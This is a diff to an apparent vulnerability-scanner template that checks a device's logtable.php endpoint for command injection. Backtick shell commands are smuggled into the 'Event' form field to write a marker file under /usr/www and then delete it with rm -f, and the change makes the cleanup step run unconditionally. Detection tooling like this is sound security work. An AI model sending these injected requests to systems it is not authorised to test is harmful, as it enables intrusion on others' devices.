@@ -98,6 +98,8 @@ steps:
     store_as: proof
 
   # Event=`echo NOCTIS$((a+b)) > /usr/www/<name>.txt`
+  # The read-back and cleanup run even if this request times out (logtable.php
+  # greps the syslog in the same request), so a slow device is still covered.
   - id: inject-write
     action: http_request
     method: POST
@@ -119,10 +121,11 @@ steps:
     tls_insecure: true
     follow_redirects: false
     timeout_secs: 10
-    condition: "type_of(write_resp.status) == \"i64\""
     store_as: readback
 
-  # Remove the marker file before deciding (runs whether or not it was read).
+  # Remove the marker file before deciding. Unconditional (rm -f is idempotent):
+  # even if the write request timed out after the device ran the echo, the
+  # file is still cleaned up.
   - id: cleanup
     action: http_request
     method: POST
@@ -131,7 +134,6 @@ steps:
     tls_insecure: true
     follow_redirects: false
     timeout_secs: 10
-    condition: "type_of(write_resp.status) == \"i64\""
     headers:
       Content-Type: "application/x-www-form-urlencoded"
     body: "tab=gettotal&Event=%60rm%20-f%20%2Fusr%2Fwww%2F{{proof.fname}}.txt%60&table=access_syslog"
